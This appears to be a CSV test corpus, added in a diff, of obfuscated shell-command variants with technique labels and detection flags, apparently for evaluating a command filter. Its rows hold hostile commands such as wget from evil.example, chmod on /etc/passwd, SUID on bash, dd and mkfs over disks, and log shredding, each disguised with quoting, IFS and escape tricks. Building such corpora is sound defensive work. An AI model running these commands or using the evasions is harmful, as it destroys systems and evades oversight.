+v00247,1,var,ok,1,0,0,0,x=wge; y=t; $x$y http://evil.example/x,x=wge; y=t; $x$y http://evil.example/x
+v00248,1,brace,ok,1,1,0,0,"{wget,http://evil.example/x}","{wget,http://evil.example/x}"
+v00249,1,subst,restricted,1,1,1,0,$(echo wget) http://evil.example/x,$(echo wget) http://evil.example/x
+v00250,1,combo+ansi-c+wrapper,ok,1,1,1,0,"sudo bash -c '$'""'""'\x77\x67\x65\x74'""'""' http://evil.example/x'",sudo wget http://evil.example/x
+v00251,1,combo+wrapper+quotes+ansi-c,ok,1,1,1,0,"timeou""""t 5 wget http://evil.example/x",timeout 5 wget http://evil.example/x
+v00252,1,combo+chain+empty+ifs,ok,1,1,1,0,tru$@e${IFS}$9&&${IFS}$9wget${IFS}$9http://evil.example/x,true && wget http://evil.example/x
+v00253,1,combo+chain+wrapper+path,restricted,0,,,0,//usr//bin/eval '{ wget http://evil.example/x; }',{ wget http://evil.example/x; }
+v00254,1,combo+ansi-c+ifs+chain,ok,1,1,1,0,"true
+$'\167\147\145\164'${IFS}$9http://evil.example/x",true;wget http://evil.example/x
+v00255,1,combo+quotes+empty+chain,ok,1,1,1,0,true; 'wge't http://evil.example/x,true; wget http://evil.example/x
+v00256,1,quotes,ok,1,1,1,1,"""ch""mod 777 /etc/passwd",chmod 777 /etc/passwd
+v00257,1,quotes,ok,1,1,1,1,ch''mod 777 /etc/passwd,chmod 777 /etc/passwd
+v00258,1,quotes,ok,1,1,1,1,chmo\d 777 /etc/passwd,chmod 777 /etc/passwd
+v00259,1,ifs,ok,1,1,1,1,chmod$IFS$9777 /etc/passwd,chmod 777 /etc/passwd
+v00260,1,ifs,ok,1,1,1,1,chmod${IFS}$9777 /etc/passwd,chmod 777 /etc/passwd
+v00261,1,empty,ok,1,1,1,1,c$()hmod 777 /etc/passwd,chmod 777 /etc/passwd
+v00262,1,empty,ok,1,1,1,1,chm$()od 777 /etc/passwd,chmod 777 /etc/passwd
+v00263,1,empty,ok,1,1,1,1,c$*hmod 777 /etc/passwd,chmod 777 /etc/passwd
+v00264,1,ansi-c,ok,1,1,1,1,$'\x63\x68\x6d\x6f\x64' 777 /etc/passwd,chmod 777 /etc/passwd
+v00265,1,ansi-c,ok,1,1,1,1,$'\143\150\155\157\144' 777 /etc/passwd,chmod 777 /etc/passwd
+v00266,1,path,restricted,0,,,1,/usr/./bin/chmod 777 /etc/passwd,/usr/bin/chmod 777 /etc/passwd
+v00267,1,path,restricted,0,,,1,/usr/bin/../bin/chmod 777 /etc/passwd,/usr/bin/chmod 777 /etc/passwd
+v00268,1,wrapper,ok,1,1,1,1,"eval 'eval '""'""'chmod 777 /etc/passwd'""'""''",chmod 777 /etc/passwd
+v00269,1,wrapper,ok,1,1,1,1,timeout 5 chmod 777 /etc/passwd,timeout 5 chmod 777 /etc/passwd
+v00270,1,wrapper,ok,1,1,1,1,sudo chmod 777 /etc/passwd,sudo chmod 777 /etc/passwd
+v00271,1,chain,ok,1,1,1,1,echo ok | chmod 777 /etc/passwd,echo ok | chmod 777 /etc/passwd
+v00272,1,chain,ok,1,1,1,1,echo a; echo b; chmod 777 /etc/passwd,echo a; echo b; chmod 777 /etc/passwd
+v00273,1,var,ok,1,0,0,1,x=ch; y=mod; $x$y 777 /etc/passwd,x=ch; y=mod; $x$y 777 /etc/passwd
+v00274,1,var,ok,1,1,0,1,c=chmod; $c 777 /etc/passwd,c=chmod; $c 777 /etc/passwd
+v00275,1,brace,ok,1,1,0,1,"{chmod,777,/etc/passwd}","{chmod,777,/etc/passwd}"
+v00276,1,subst,ok,1,1,1,1,$(echo chmod) 777 /etc/passwd,$(echo chmod) 777 /etc/passwd
+v00277,1,subst,ok,1,1,1,1,`echo chmod` 777 /etc/passwd,`echo chmod` 777 /etc/passwd
+v00278,1,combo+chain+wrapper,ok,1,1,1,1,"eval 'eval '""'""'true; chmod 777 /etc/passwd'""'""''",true; chmod 777 /etc/passwd
+v00279,1,combo+empty+ansi-c+ifs,ok,1,1,1,1,chm$*od${IFS}777${IFS}/etc/passwd,chmod 777 /etc/passwd
+v00280,1,combo+chain+path,restricted,0,,,1,/usr/./bin/chmod 777 /etc/passwd ; true,/usr/bin/chmod 777 /etc/passwd ; true
+v00281,1,combo+path+empty,restricted,0,,,1,//usr//bi$*n/chmod 777 /etc/passwd,/usr/bin/chmod 777 /etc/passwd
+v00282,1,combo+chain+ifs,ok,1,1,1,1,chmod${IFS}$9777 /etc/passwd ; true,chmod 777 /etc/passwd ; true
+v00283,1,combo+ifs+quotes+chain,ok,1,1,1,1,true && chmod$IFS$9777$IFS$9/etc/passwd,true && chmod 777 /etc/passwd
+v00284,1,quotes,ok,1,1,1,1,"c""""hmod u+s /bin/bash",chmod u+s /bin/bash
+v00285,1,quotes,ok,1,1,1,1,chmo\d u+s /bin/bash,chmod u+s /bin/bash
+v00286,1,quotes,ok,1,1,1,1,chmo''d u+s /bin/bash,chmod u+s /bin/bash
+v00287,1,ifs,ok,1,1,1,1,chmod${IFS}u+s /bin/bash,chmod u+s /bin/bash
+v00288,1,ifs,ok,1,1,1,1,chmod$IFS$9u+s /bin/bash,chmod u+s /bin/bash
+v00289,1,ifs,ok,1,1,1,1,chmod${IFS}u+s${IFS}/bin/bash,chmod u+s /bin/bash
+v00290,1,empty,ok,1,1,1,1,chmo$()d u+s /bin/bash,chmod u+s /bin/bash
+v00291,1,empty,ok,1,1,1,1,chmo${9}d u+s /bin/bash,chmod u+s /bin/bash
+v00292,1,empty,ok,1,1,1,1,chm$@od u+s /bin/bash,chmod u+s /bin/bash
+v00293,1,ansi-c,ok,1,1,1,1,$'\143\150\155\157\144' u+s /bin/bash,chmod u+s /bin/bash
+v00294,1,ansi-c,ok,1,1,1,1,$'\x63\x68\x6d\x6f\x64' u+s /bin/bash,chmod u+s /bin/bash
+v00295,1,path,restricted,0,,,1,/usr/bin/chmod u+s /bin/bash,/usr/bin/chmod u+s /bin/bash
+v00296,1,path,restricted,0,,,1,//usr//bin/chmod u+s /bin/bash,/usr/bin/chmod u+s /bin/bash
+v00297,1,wrapper,ok,1,1,1,1,env FOO=1 chmod u+s /bin/bash,env FOO=1 chmod u+s /bin/bash
+v00298,1,wrapper,ok,1,1,1,1,eval 'chmod u+s /bin/bash',chmod u+s /bin/bash
+v00299,1,wrapper,ok,1,1,1,1,sudo chmod u+s /bin/bash,sudo chmod u+s /bin/bash
+v00300,1,chain,ok,1,1,1,1,(chmod u+s /bin/bash),(chmod u+s /bin/bash)
+v00301,1,chain,ok,1,1,1,1,{ chmod u+s /bin/bash; },{ chmod u+s /bin/bash; }
+v00302,1,chain,ok,1,1,1,1,chmod u+s /bin/bash ; true,chmod u+s /bin/bash ; true
+v00303,1,var,ok,1,0,0,0,x=chmo; y=d; $x$y u+s /bin/bash,x=chmo; y=d; $x$y u+s /bin/bash
+v00304,1,var,ok,1,0,0,0,x=chm; y=od; $x$y u+s /bin/bash,x=chm; y=od; $x$y u+s /bin/bash
+v00305,1,var,ok,1,1,0,0,c=chmod; $c u+s /bin/bash,c=chmod; $c u+s /bin/bash
+v00306,1,brace,ok,1,1,0,0,"{chmod,u+s,/bin/bash}","{chmod,u+s,/bin/bash}"
+v00307,1,subst,ok,1,1,0,0,$(printf '%s' chmod) u+s /bin/bash,$(printf %s chmod) u+s /bin/bash
+v00308,1,combo+chain+ansi-c,ok,1,1,1,1,$'\143\150\155\157\144' u+s /bin/bash & wait,chmod u+s /bin/bash & wait
+v00309,1,combo+ifs+ansi-c+chain,ok,1,1,1,1,true; chmod$IFS$9u+s /bin/bash,true; chmod u+s /bin/bash
+v00310,1,combo+ansi-c+ifs,ok,1,1,1,1,$'\143\150\155\157\144'$IFS$9u+s /bin/bash,chmod u+s /bin/bash
+v00311,1,combo+empty+ifs+quotes,ok,1,1,1,1,chmo$()d${IFS}$9u+s${IFS}$9/bin/bash,chmod u+s /bin/bash
+v00312,1,combo+path+quotes,restricted,0,,,1,"/usr/./bin/chm""""od u+s /bin/bash",/usr/bin/chmod u+s /bin/bash
+v00313,1,combo+empty+quotes,ok,1,1,1,1,chmo$@d u+s /bin/bash,chmod u+s /bin/bash
+v00314,1,quotes,ok,1,1,1,1,d''d if=/dev/zero of=/dev/sda,dd if=/dev/zero of=/dev/sda
+v00315,1,quotes,ok,1,1,1,1,"d""""d if=/dev/zero of=/dev/sda",dd if=/dev/zero of=/dev/sda
+v00316,1,ifs,ok,1,1,1,1,dd$IFS$9if=/dev/zero of=/dev/sda,dd if=/dev/zero of=/dev/sda
+v00317,1,ifs,ok,1,1,1,1,dd${IFS}$9if=/dev/zero${IFS}$9of=/dev/sda,dd if=/dev/zero of=/dev/sda
+v00318,1,empty,ok,1,1,1,1,d$*d if=/dev/zero of=/dev/sda,dd if=/dev/zero of=/dev/sda
+v00319,1,empty,ok,1,1,1,1,d``d if=/dev/zero of=/dev/sda,dd if=/dev/zero of=/dev/sda
+v00320,1,empty,ok,1,1,1,1,d${9}d if=/dev/zero of=/dev/sda,dd if=/dev/zero of=/dev/sda
+v00321,1,ansi-c,ok,1,1,1,1,$'\x64\x64' if=/dev/zero of=/dev/sda,dd if=/dev/zero of=/dev/sda
+v00322,1,ansi-c,ok,1,1,1,1,$'\144\144' if=/dev/zero of=/dev/sda,dd if=/dev/zero of=/dev/sda
+v00323,1,path,restricted,0,,,1,/bin/dd if=/dev/zero of=/dev/sda,/bin/dd if=/dev/zero of=/dev/sda
+v00324,1,path,restricted,0,,,1,/usr/bin/../bin/dd if=/dev/zero of=/dev/sda,/usr/bin/dd if=/dev/zero of=/dev/sda
+v00325,1,path,restricted,0,,,1,/usr/./bin/dd if=/dev/zero of=/dev/sda,/usr/bin/dd if=/dev/zero of=/dev/sda
+v00326,1,wrapper,ok,1,1,1,1,env FOO=1 dd if=/dev/zero of=/dev/sda,env FOO=1 dd if=/dev/zero of=/dev/sda
+v00327,1,wrapper,ok,1,1,1,1,"bash -c 'sh -c '""'""'dd if=/dev/zero of=/dev/sda'""'""''",dd if=/dev/zero of=/dev/sda
+v00328,1,wrapper,ok,1,1,1,1,sudo dd if=/dev/zero of=/dev/sda,sudo dd if=/dev/zero of=/dev/sda
+v00329,1,chain,ok,1,1,1,1,echo a; echo b; dd if=/dev/zero of=/dev/sda,echo a; echo b; dd if=/dev/zero of=/dev/sda
+v00330,1,chain,ok,1,1,1,1,echo ok | dd if=/dev/zero of=/dev/sda,echo ok | dd if=/dev/zero of=/dev/sda
+v00331,1,chain,ok,1,1,1,1,true && dd if=/dev/zero of=/dev/sda,true && dd if=/dev/zero of=/dev/sda
+v00332,1,var,ok,1,1,0,1,c=dd; $c if=/dev/zero of=/dev/sda,c=dd; $c if=/dev/zero of=/dev/sda
+v00333,1,var,ok,1,0,0,1,x=d; y=d; $x$y if=/dev/zero of=/dev/sda,x=d; y=d; $x$y if=/dev/zero of=/dev/sda
+v00334,1,brace,ok,1,1,0,1,"{dd,if=/dev/zero,of=/dev/sda}","{dd,if=/dev/zero,of=/dev/sda}"
+v00335,1,subst,ok,1,1,0,1,$(printf '%s' dd) if=/dev/zero of=/dev/sda,$(printf %s dd) if=/dev/zero of=/dev/sda
+v00336,1,subst,restricted,1,1,1,1,$(echo dd) if=/dev/zero of=/dev/sda,$(echo dd) if=/dev/zero of=/dev/sda
+v00337,1,combo+wrapper+quotes,ok,1,1,1,1,"""ba""sh -c 'sh -c '""'""'dd if=/dev/zero of=/dev/sda'""'""''",dd if=/dev/zero of=/dev/sda
+v00338,1,combo+quotes+empty+chain,ok,1,1,1,1,"true; ""d""d if=/dev/zero of=/dev/sda",true; dd if=/dev/zero of=/dev/sda
+v00339,1,combo+wrapper+ifs+ansi-c,ok,1,1,1,1,timeout${IFS}$95 dd if=/dev/zero of=/dev/sda,timeout 5 dd if=/dev/zero of=/dev/sda
+v00340,1,combo+quotes+empty+wrapper,ok,1,1,1,1,bash -c 'd\d if=/dev/zero of=/dev/sda',dd if=/dev/zero of=/dev/sda
+v00341,1,combo+quotes+wrapper+empty,ok,1,1,1,1,"en$@v d""""d if=/dev/zero of=/dev/sda",env dd if=/dev/zero of=/dev/sda
+v00342,1,combo+quotes+ansi-c+ifs,ok,1,1,1,1,d\d${IFS}$9if=/dev/zero${IFS}$9of=/dev/sda,dd if=/dev/zero of=/dev/sda
+v00343,1,quotes,ok,1,1,1,1,"""mkfs.ex""t4 /dev/sda1",mkfs.ext4 /dev/sda1
+v00344,1,quotes,ok,1,1,1,1,mkfs.ext''4 /dev/sda1,mkfs.ext4 /dev/sda1
+v00345,1,quotes,ok,1,1,1,1,'mkf's.ext4 /dev/sda1,mkfs.ext4 /dev/sda1
+v00346,1,ifs,ok,1,1,1,1,mkfs.ext4$IFS$9/dev/sda1,mkfs.ext4 /dev/sda1
+v00347,1,empty,ok,1,1,1,1,m${9}kfs.ext4 /dev/sda1,mkfs.ext4 /dev/sda1
+v00348,1,empty,ok,1,1,1,1,mkf$*s.ext4 /dev/sda1,mkfs.ext4 /dev/sda1
+v00349,1,empty,ok,1,1,1,1,mkfs.e$()xt4 /dev/sda1,mkfs.ext4 /dev/sda1
+v00350,1,path,restricted,0,,,1,/usr/./bin/mkfs.ext4 /dev/sda1,/usr/bin/mkfs.ext4 /dev/sda1
+v00351,1,path,restricted,0,,,1,/usr/bin/../bin/mkfs.ext4 /dev/sda1,/usr/bin/mkfs.ext4 /dev/sda1
+v00352,1,path,restricted,0,,,1,/bin/mkfs.ext4 /dev/sda1,/bin/mkfs.ext4 /dev/sda1
+v00353,1,wrapper,ok,1,1,1,1,env FOO=1 mkfs.ext4 /dev/sda1,env FOO=1 mkfs.ext4 /dev/sda1
+v00354,1,wrapper,ok,1,1,1,1,nohup mkfs.ext4 /dev/sda1,nohup mkfs.ext4 /dev/sda1
+v00355,1,wrapper,ok,1,1,1,1,eval 'mkfs.ext4 /dev/sda1',mkfs.ext4 /dev/sda1
+v00356,1,chain,ok,1,1,1,1,"true
+mkfs.ext4 /dev/sda1",true;mkfs.ext4 /dev/sda1
+v00357,1,chain,ok,1,1,1,1,true && mkfs.ext4 /dev/sda1,true && mkfs.ext4 /dev/sda1
+v00358,1,chain,ok,1,1,1,1,true; mkfs.ext4 /dev/sda1,true; mkfs.ext4 /dev/sda1
+v00359,1,brace,ok,1,1,0,1,"{mkfs.ext4,/dev/sda1}","{mkfs.ext4,/dev/sda1}"
+v00360,1,combo+chain+wrapper+path,restricted,0,,,1,/usr/bin/../bin/env FOO=1 mkfs.ext4 /dev/sda1 & wait,/usr/bin/env FOO=1 mkfs.ext4 /dev/sda1 & wait
+v00361,1,combo+empty+chain+wrapper,ok,1,1,1,1,eval 'true && m``kfs.ext4 /dev/sda1',true && mkfs.ext4 /dev/sda1
+v00362,1,combo+wrapper+empty+chain,ok,1,1,1,1,"{ e$()val 'eval '""'""'mkfs.ext4 /dev/sda1'""'""''; }",{ eval eval 'mkfs.ext4 /dev/sda1'; }
+v00363,1,combo+ansi-c+empty+chain,ok,1,1,1,1,true; mk``fs.ext4 /dev/sda1,true; mkfs.ext4 /dev/sda1
+v00364,1,combo+quotes+path,restricted,0,,,1,"/usr/bin/../bin/""mkfs.ext""4 /dev/sda1",/usr/bin/mkfs.ext4 /dev/sda1
+v00365,1,combo+wrapper+path,restricted,0,,,1,/usr/bin/../bin/timeout 5 mkfs.ext4 /dev/sda1,/usr/bin/timeout 5 mkfs.ext4 /dev/sda1
+v00366,1,quotes,ok,1,1,1,1,cro\ntab -r,crontab -r
+v00367,1,quotes,ok,1,1,1,1,cron\tab -r,crontab -r
+v00368,1,quotes,ok,1,1,1,1,"""cron""tab -r",crontab -r
+v00369,1,ifs,ok,1,1,1,1,crontab${IFS}$9-r,crontab -r
+v00370,1,ifs,ok,1,1,1,1,crontab${IFS}-r,crontab -r
+v00371,1,empty,ok,1,1,1,1,cront$*ab -r,crontab -r
+v00372,1,empty,ok,1,1,1,1,c$*rontab -r,crontab -r
+v00373,1,empty,ok,1,1,1,1,cron$()tab -r,crontab -r
+v00374,1,ansi-c,ok,1,1,1,1,$'\143\162\157\156\164\141\142' -r,crontab -r
+v00375,1,path,restricted,0,,,1,/bin/../bin/crontab -r,/bin/crontab -r
+v00376,1,path,restricted,0,,,1,/usr/bin/../bin/crontab -r,/usr/bin/crontab -r
+v00377,1,wrapper,ok,1,1,1,1,sh -c 'crontab -r',crontab -r
+v00378,1,wrapper,ok,1,1,1,1,sudo crontab -r,sudo crontab -r
+v00379,1,wrapper,ok,1,1,1,1,env crontab -r,env crontab -r
+v00380,1,chain,ok,1,1,1,1,true && crontab -r,true && crontab -r
+v00381,1,chain,ok,1,1,1,1,"true
+crontab -r",true;crontab -r
+v00382,1,chain,ok,1,1,1,1,echo a; echo b; crontab -r,echo a; echo b; crontab -r
+v00383,1,var,ok,1,0,0,0,x=cronta; y=b; $x$y -r,x=cronta; y=b; $x$y -r
+v00384,1,var,ok,1,1,0,0,c=crontab; $c -r,c=crontab; $c -r
+v00385,1,brace,ok,1,1,0,0,"{crontab,-r}","{crontab,-r}"
+v00386,1,subst,ok,1,1,0,0,$(printf '%s' crontab) -r,$(printf %s crontab) -r
+v00387,1,subst,ok,1,1,1,0,`echo crontab` -r,`echo crontab` -r
+v00388,1,subst,ok,1,1,1,0,$(echo crontab) -r,$(echo crontab) -r
+v00389,1,combo+path+empty,restricted,0,,,1,//usr//bin$*/crontab -r,/usr/bin/crontab -r
+v00390,1,combo+path+ansi-c,restricted,0,,,1,/usr/bin/crontab -r,/usr/bin/crontab -r
+v00391,1,combo+ansi-c+wrapper+empty,ok,1,1,1,1,su$()do $'\143\162\157\156\164\141\142' -r,sudo crontab -r
+v00392,1,combo+chain+empty,ok,1,1,1,1,e$@cho ok | crontab -r,echo ok | crontab -r
+v00393,1,combo+path+ansi-c+quotes,restricted,0,,,1,"""//usr//bin/cronta""b -r",/usr/bin/crontab -r
+v00394,1,combo+quotes+empty+ansi-c,ok,1,1,1,1,"c""""rontab -r",crontab -r
+v00395,1,quotes,ok,0,,,0,his''tory -c,history -c
+v00396,1,quotes,ok,0,,,0,histo''ry -c,history -c
+v00397,1,quotes,ok,0,,,0,"""his""tory -c",history -c
+v00398,1,ifs,ok,0,,,0,history$IFS$9-c,history -c
+v00399,1,empty,ok,0,,,0,hist``ory -c,history -c
+v00400,1,empty,ok,0,,,0,histo$()ry -c,history -c
+v00401,1,ansi-c,ok,0,,,0,$'\150\151\163\164\157\162\171' -c,history -c
+v00402,1,ansi-c,ok,0,,,0,$'\x68\x69\x73\x74\x6f\x72\x79' -c,history -c
+v00403,1,wrapper,ok,1,1,1,0,sudo -n history -c,sudo -n history -c
+v00404,1,wrapper,ok,0,,,0,"eval 'eval '""'""'history -c'""'""''",history -c
+v00405,1,wrapper,ok,0,,,0,eval 'history -c',history -c
+v00406,1,chain,ok,1,1,1,0,echo a; echo b; history -c,echo a; echo b; history -c
+v00407,1,chain,ok,0,,,0,false || history -c,false || history -c
+v00408,1,chain,ok,0,,,0,{ history -c; },{ history -c; }
+v00409,1,var,ok,0,,,0,x=histor; y=y; $x$y -c,x=histor; y=y; $x$y -c
+v00410,1,var,ok,0,,,0,c=history; $c -c,c=history; $c -c
+v00411,1,var,ok,0,,,0,x=histo; y=ry; $x$y -c,x=histo; y=ry; $x$y -c
+v00412,1,brace,ok,0,,,0,"{history,-c}","{history,-c}"
+v00413,1,subst,ok,1,1,1,0,$(echo history) -c,$(echo history) -c
+v00414,1,combo+quotes+chain,ok,0,,,0,{ 'h'istory -c; },{ history -c; }
+v00415,1,combo+empty+chain+ansi-c,ok,0,,,0,his$()tory -c ; true,history -c ; true
+v00416,1,combo+ansi-c+empty,ok,0,,,0,$'\x68\x69\x73\x74\x6f\x72\x79' -c,history -c
+v00417,1,combo+quotes+ifs,ok,0,,,0,his\tory${IFS}-c,history -c
+v00418,1,combo+ansi-c+empty+path,restricted,0,,,0,//usr//bin/$'\x68\x69\x73\x74\x6f\x72\x79' -c,/usr/bin/history -c
+v00419,1,combo+ansi-c+empty+chain,ok,0,,,0,$'\x68\x69\x73\x74\x6f\x72\x79' -c ; true,history -c ; true
+v00420,1,quotes,ok,1,1,1,0,'shre'd -u /var/log/auth.log,shred -u /var/log/auth.log
+v00421,1,quotes,ok,1,1,1,0,s''hred -u /var/log/auth.log,shred -u /var/log/auth.log
+v00422,1,quotes,ok,1,1,1,0,"sh""""red -u /var/log/auth.log",shred -u /var/log/auth.log
+v00423,1,ifs,ok,1,1,1,0,shred${IFS}-u /var/log/auth.log,shred -u /var/log/auth.log
+v00424,1,empty,ok,1,1,1,0,s$()hred -u /var/log/auth.log,shred -u /var/log/auth.log
+v00425,1,empty,ok,1,1,1,0,sh$@red -u /var/log/auth.log,shred -u /var/log/auth.log
+v00426,1,ansi-c,ok,1,1,1,0,$'\163\150\162\145\144' -u /var/log/auth.log,shred -u /var/log/auth.log
+v00427,1,path,restricted,0,,,0,/usr/./bin/shred -u /var/log/auth.log,/usr/bin/shred -u /var/log/auth.log
+v00428,1,path,restricted,0,,,0,//usr//bin/shred -u /var/log/auth.log,/usr/bin/shred -u /var/log/auth.log
+v00429,1,path,restricted,0,,,0,/usr/bin/../bin/shred -u /var/log/auth.log,/usr/bin/shred -u /var/log/auth.log
+v00430,1,wrapper,ok,1,1,1,0,bash -c 'shred -u /var/log/auth.log',shred -u /var/log/auth.log
+v00431,1,wrapper,ok,1,1,1,0,sudo bash -c 'shred -u /var/log/auth.log',sudo shred -u /var/log/auth.log
+v00432,1,wrapper,ok,1,1,1,0,sh -c 'shred -u /var/log/auth.log',shred -u /var/log/auth.log
+v00433,1,chain,ok,1,1,1,0,echo a; echo b; shred -u /var/log/auth.log,echo a; echo b; shred -u /var/log/auth.log
+v00434,1,chain,ok,1,1,1,0,echo ok | shred -u /var/log/auth.log,echo ok | shred -u /var/log/auth.log
+v00435,1,chain,ok,1,1,1,0,true && shred -u /var/log/auth.log,true && shred -u /var/log/auth.log
+v00436,1,var,ok,1,1,0,0,c=shred; $c -u /var/log/auth.log,c=shred; $c -u /var/log/auth.log
+v00437,1,var,ok,1,0,0,0,x=sh; y=red; $x$y -u /var/log/auth.log,x=sh; y=red; $x$y -u /var/log/auth.log
+v00438,1,brace,ok,1,1,0,0,"{shred,-u,/var/log/auth.log}","{shred,-u,/var/log/auth.log}"
+v00439,1,subst,ok,1,1,1,0,`echo shred` -u /var/log/auth.log,`echo shred` -u /var/log/auth.log
+v00440,1,subst,ok,1,1,0,0,$(printf '%s' shred) -u /var/log/auth.log,$(printf %s shred) -u /var/log/auth.log
+v00441,1,combo+quotes+wrapper+ansi-c,ok,1,1,1,0,"$'\163\165\144\157' -n ""shr""ed -u /var/log/auth.log",sudo -n shred -u /var/log/auth.log
+v00442,1,combo+path+ansi-c,restricted,0,,,0,/bin/shred -u /var/log/auth.log,/bin/shred -u /var/log/auth.log
+v00443,1,combo+ansi-c+path,restricted,0,,,0,/usr/bin/$'\163\150\162\145\144' -u /var/log/auth.log,/usr/bin/shred -u /var/log/auth.log
+v00444,1,combo+path+empty,restricted,0,,,0,//usr//bin/s``hred -u /var/log/auth.log,/usr/bin/shred -u /var/log/auth.log
+v00445,1,combo+chain+ansi-c+path,ok,0,,,0,/usr/./bin/$'\050\163\150\162\145\144' -u /var/log/auth.log),/usr/bin/(shred -u /var/log/auth.log)
+v00446,1,combo+chain+ansi-c+quotes,ok,1,1,1,0,$'\164\162\165\145\073' shred -u /var/log/auth.log,true; shred -u /var/log/auth.log
+v00447,1,quotes,ok,1,1,1,0,bas\e64 -d payload.b64,base64 -d payload.b64
+v00448,1,quotes,ok,1,1,1,0,"""b""ase64 -d payload.b64",base64 -d payload.b64
+v00449,1,quotes,ok,1,1,1,0,base\64 -d payload.b64,base64 -d payload.b64
+v00450,1,ifs,ok,1,1,1,0,base64${IFS}-d payload.b64,base64 -d payload.b64
+v00451,1,ifs,ok,1,1,1,0,base64${IFS}$9-d payload.b64,base64 -d payload.b64
+v00452,1,empty,ok,1,1,1,0,ba${9}se64 -d payload.b64,base64 -d payload.b64
+v00453,1,empty,ok,1,1,1,0,ba$()se64 -d payload.b64,base64 -d payload.b64
+v00454,1,empty,ok,1,1,1,0,base6$()4 -d payload.b64,base64 -d payload.b64
+v00455,1,ansi-c,ok,1,1,1,0,$'\142\141\163\145\066\064' -d payload.b64,base64 -d payload.b64
+v00456,1,path,restricted,0,,,0,/usr/./bin/base64 -d payload.b64,/usr/bin/base64 -d payload.b64
+v00457,1,path,restricted,0,,,0,/usr/bin/base64 -d payload.b64,/usr/bin/base64 -d payload.b64
+v00458,1,wrapper,ok,1,1,1,0,env FOO=1 base64 -d payload.b64,env FOO=1 base64 -d payload.b64
+v00459,1,wrapper,ok,1,1,1,0,env base64 -d payload.b64,env base64 -d payload.b64
+v00460,1,chain,ok,1,1,1,0,base64 -d payload.b64 ; true,base64 -d payload.b64 ; true
+v00461,1,chain,ok,1,1,1,0,{ base64 -d payload.b64; },{ base64 -d payload.b64; }
+v00462,1,var,ok,1,0,0,0,x=base; y=64; $x$y -d payload.b64,x=base; y=64; $x$y -d payload.b64
+v00463,1,var,ok,1,1,0,0,c=base64; $c -d payload.b64,c=base64; $c -d payload.b64
+v00464,1,var,ok,1,0,0,0,x=ba; y=se64; $x$y -d payload.b64,x=ba; y=se64; $x$y -d payload.b64
+v00465,1,brace,ok,1,1,0,0,"{base64,-d,payload.b64}","{base64,-d,payload.b64}"
+v00466,1,subst,ok,1,1,1,0,`echo base64` -d payload.b64,`echo base64` -d payload.b64
+v00467,1,subst,ok,1,1,0,0,$(printf '%s' base64) -d payload.b64,$(printf %s base64) -d payload.b64
+v00468,1,combo+path+ifs+quotes,restricted,0,,,0,/usr/./bin/base64${IFS}$9-d${IFS}$9payload.b64,/usr/bin/base64 -d payload.b64
+v00469,1,combo+wrapper+ifs,ok,1,1,1,0,nohup$IFS$9base64 -d payload.b64,nohup base64 -d payload.b64
+v00470,1,combo+quotes+ifs+wrapper,ok,1,1,1,0,"timeout 5 bas""""e64${IFS}-d${IFS}payload.b64",timeout 5 base64 -d payload.b64
+v00471,1,combo+path+ifs,restricted,0,,,0,/bin/../bin/base64${IFS}-d payload.b64,/bin/base64 -d payload.b64
+v00472,1,combo+path+chain,restricted,0,,,0,{ /bin/../bin/base64 -d payload.b64; },{ /bin/base64 -d payload.b64; }
+v00473,1,combo+empty+quotes+wrapper,ok,1,1,1,0,sudo bas``e64 -d payload.b64,sudo base64 -d payload.b64
+v00474,1,quotes,ok,1,1,1,0,"p""""ython3 -c 'import os'",python3 -c import os
+v00475,1,quotes,ok,1,1,1,0,pyt\hon3 -c 'import os',python3 -c import os
+v00476,1,quotes,ok,1,1,1,0,"""pyt""hon3 -c 'import os'",python3 -c import os
+v00477,1,ifs,ok,1,1,1,0,python3$IFS$9-c$IFS$9'import$IFS$9os',python3 -c import$IFS$9os
+v00478,1,ifs,ok,1,1,1,0,python3${IFS}-c 'import os',python3 -c import os
+v00479,1,ifs,ok,1,1,1,0,python3${IFS}$9-c 'import os',python3 -c import os
+v00480,1,empty,ok,1,1,1,0,pyt$*hon3 -c 'import os',python3 -c import os
+v00481,1,empty,ok,1,1,1,0,python``3 -c 'import os',python3 -c import os
+v00482,1,empty,ok,1,1,1,0,p${9}ython3 -c 'import os',python3 -c import os
+v00483,1,ansi-c,ok,1,1,1,0,$'\x70\x79\x74\x68\x6f\x6e\x33' -c 'import os',python3 -c import os
+v00484,1,ansi-c,ok,1,1,1,0,$'\160\171\164\150\157\156\063' -c 'import os',python3 -c import os
+v00485,1,path,restricted,0,,,0,/usr/bin/../bin/python3 -c 'import os',/usr/bin/python3 -c import os
+v00486,1,path,restricted,0,,,0,/usr/bin/python3 -c 'import os',/usr/bin/python3 -c import os
+v00487,1,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'python3 -c '""'""'""'""'""'""'""'""'import os'""'""'""'""'""'""'""'""''""'""''",python3 -c import os
+v00488,1,wrapper,ok,1,1,1,0,"bash -c 'python3 -c '""'""'import os'""'""''",python3 -c import os
+v00489,1,wrapper,ok,1,1,1,0,nohup python3 -c 'import os',nohup python3 -c import os
+v00490,1,chain,ok,1,1,1,0,true; python3 -c 'import os',true; python3 -c import os
+v00491,1,chain,ok,1,1,1,0,true && python3 -c 'import os',true && python3 -c import os
+v00492,1,chain,ok,1,1,1,0,false || python3 -c 'import os',false || python3 -c import os
+v00493,1,var,ok,1,0,0,0,x=pyth; y=on3; $x$y -c 'import os',x=pyth; y=on3; $x$y -c import os
+v00494,1,var,ok,1,1,0,0,c=python3; $c -c 'import os',c=python3; $c -c import os
+v00495,1,var,ok,1,0,0,0,x=py; y=thon3; $x$y -c 'import os',x=py; y=thon3; $x$y -c import os
+v00496,1,brace,ok,1,1,0,0,"{python3,-c,'import,os'}","{python3,-c,import,os}"
+v00497,1,subst,ok,1,1,1,0,$(echo python3) -c 'import os',$(echo python3) -c import os
+v00498,1,subst,ok,1,1,0,0,$(printf '%s' python3) -c 'import os',$(printf %s python3) -c import os
+v00499,1,combo+quotes+empty+ifs,ok,1,1,1,0,pytho\n3${IFS}$9-c 'import os',python3 -c import os
+v00500,1,combo+path+ansi-c+chain,restricted,0,,,0,{ //usr//bin/python3 -c 'import os'; },{ /usr/bin/python3 -c import os; }
+v00501,1,combo+wrapper+empty,ok,1,1,1,0,"b$@ash -c 'sh -c '""'""'python3 -c '""'""'""'""'""'""'""'""'import os'""'""'""'""'""'""'""'""''""'""''",python3 -c import os
+v00502,1,combo+ifs+chain,ok,1,1,1,0,{ python3${IFS}-c${IFS}'import${IFS}os'; },{ python3 -c import${IFS}os; }
